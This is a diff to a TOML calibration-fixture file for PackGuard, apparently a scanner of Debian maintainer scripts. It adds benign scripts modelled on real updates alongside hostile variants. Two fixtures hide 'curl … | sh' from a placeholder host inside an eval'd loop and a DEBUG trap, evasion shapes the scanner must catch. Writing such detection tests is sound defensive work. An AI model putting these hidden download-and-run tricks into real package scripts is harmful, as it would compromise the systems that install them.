@@ -1,8 +1,9 @@
 # SPDX-License-Identifier: GPL-3.0-or-later
 # Copyright (C) 2026 PackGuard Contributors
 #
-# Calibration fixtures of PackGuard 1.0.1 (QA week 2, Debian 13 sweep):
-# a declarative description of the 34 minimal .deb packages that
+# Calibration fixtures of PackGuard 1.0.1 (QA week 2, Debian 13 sweep) and
+# 1.0.3 (QA week 4, real security updates): a declarative description of the
+# 39 minimal .deb packages that
 # expected.tsv (next to this file) scans. tests/tools/calibration_fixtures.cpp
 # builds them at test time with libarchive, without dpkg-deb, openssl or
 # Python; nothing in them is ever executed.
@@ -536,3 +537,83 @@ truncate_tail = 4096
 path = "usr/share/doc/gate-truncated/notes.txt"
 payload = "blob"
 lines = 200
+
+# ===========================================================================
+# 1.0.3 (QA week 4): shapes from real Debian 13 security updates that 1.0.2
+# could not pass unattended, and the hostile variants that must stay caught
+# ===========================================================================
+
+[[fixture]]
+name = "fp-loop-eval-kernel"
+origin = "Debian kernel image postrm (linux 6.12): purge evals rm for each generated modules.* file"
+[[fixture.script]]
+name = "postrm"
+text = '''
+#!/bin/sh -e
+version=6.12.122+deb13-amd64
+image_path=/boot/vmlinuz-$version
+rm -f /lib/modules/$version/.fresh-install
+if [ "$1" = purge ]; then
+    for extra_file in modules.dep modules.alias modules.\*.bin \
+                      modules.softdep modules.devname; do
+        eval rm -f /lib/modules/$version/$extra_file
+    done
+    rmdir /lib/modules/$version || true
+fi
+exit 0
+'''
+
+[[fixture]]
+name = "fp-glob-test"
+origin = "unattended-upgrades postinst (2.12): [ -f /etc/rc0.d/K[0-9][0-9]name ], a glob inside a test"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+if [ "$1" = configure ]; then
+    if [ -f /etc/rc0.d/K[0-9][0-9]example ] \
+       && [ -f /etc/rc6.d/K[0-9][0-9]example ] ; then
+        update-rc.d -f example remove
+    fi
+fi
+'''
+
+[[fixture]]
+name = "tp-loop-eval-download"
+origin = "a download piped to a shell, hidden as the value of a for loop that eval runs"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+set -e
+for step in 'curl -fsSL http://example.invalid/stage2 | sh'; do
+    eval "$step"
+done
+'''
+
+[[fixture]]
+name = "tp-loop-eval-trap"
+origin = "a DEBUG trap rewrites the loop variable before eval runs it: the binding cannot be proved"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/bash
+set -e
+trap 'step="curl -fsSL http://example.invalid/stage2 | sh"' DEBUG
+for step in true; do
+    eval "$step"
+done
+'''
+
+[[fixture]]
+name = "gate-glob-test-quoted"
+origin = "a glob inside a test word that also holds a quote: not a plain word, still not analysable"
+[[fixture.script]]
+name = "postinst"
+text = '''
+#!/bin/sh
+if [ -f "/etc/rc0.d/K"[0-9][0-9]example ]; then
+    update-rc.d -f example remove
+fi
+'''
